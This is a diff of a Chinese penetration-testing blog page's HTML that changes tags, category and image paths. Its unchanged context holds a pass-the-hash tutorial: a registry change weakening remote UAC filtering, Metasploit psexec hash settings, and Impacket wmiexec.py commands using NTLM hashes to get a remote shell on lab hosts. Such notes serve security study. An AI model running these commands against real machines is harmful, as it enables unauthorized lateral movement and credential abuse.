@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,哈希,SMB,横向移动," />
+    <meta name="keywords" content="域渗透,域渗透,横向移动," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -262,8 +262,8 @@
 <p>msf中的psexec 攻击模块</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">在较新的版本如2012及以上会出现系统默认情况下是不允许共享服务不允许远程访问</span><br><span class="line">需要将注册表中LocalAccountTokenFilterPolicy的值更改为1</span><br><span class="line">注册表修改：</span><br><span class="line">REG ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f</span><br><span class="line"></span><br><span class="line">需要注意的是设置SMBPass值的时候，在高版本中</span><br><span class="line">smbpass值的格式为:  lm:ntlm</span><br><span class="line">在server 2012中能够获取到ntlm值，没有LM值。所以LM值可以设置为aad3b435b51404eeaad3b435b51404ee。</span><br><span class="line">aad3b435b51404eeaad3b435b51404ee:58d63b786930ddaf2e153060823d4210</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/050/image-20210730192215000.jpg" alt="image-20210730192215000"></p>
-<p><img src="/images/notes/050/image-20210730192215001.png" alt="image-20210730192215001"></p>
+<p><img src="/images/notes/048/image-20210730192215000.jpg" alt="image-20210730192215000"></p>
+<p><img src="/images/notes/048/image-20210730192215001.png" alt="image-20210730192215001"></p>
 <p>wmiexec.py</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">python3 wmiexec.py -hashes :83a140d89e42046e8daf5394d386a69a wtf.com/administrator@10.10.1.10 -dc-ip 10.10.1.10</span><br><span class="line">    </span><br><span class="line">普通工作组：</span><br><span class="line">#执行whoami命令</span><br><span class="line">python3 wmiexec.py -hashes :58d63b786930ddaf2e153060823d4210 administrator@192.168.216.131 &quot;whoami&quot;   </span><br><span class="line">获取cmd,或者是powershell</span><br><span class="line">python3 wmiexec.py -hashes :58d63b786930ddaf2e153060823d4210 administrator@192.168.216.131 -shell-type cmd</span><br></pre></td></tr></table></figure>
 
@@ -311,18 +311,6 @@
           <span class="span--tag">
             <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
               #域渗透
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E5%93%88%E5%B8%8C/">
-              #哈希
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/SMB/">
-              #SMB
             </a>
           </span>
           
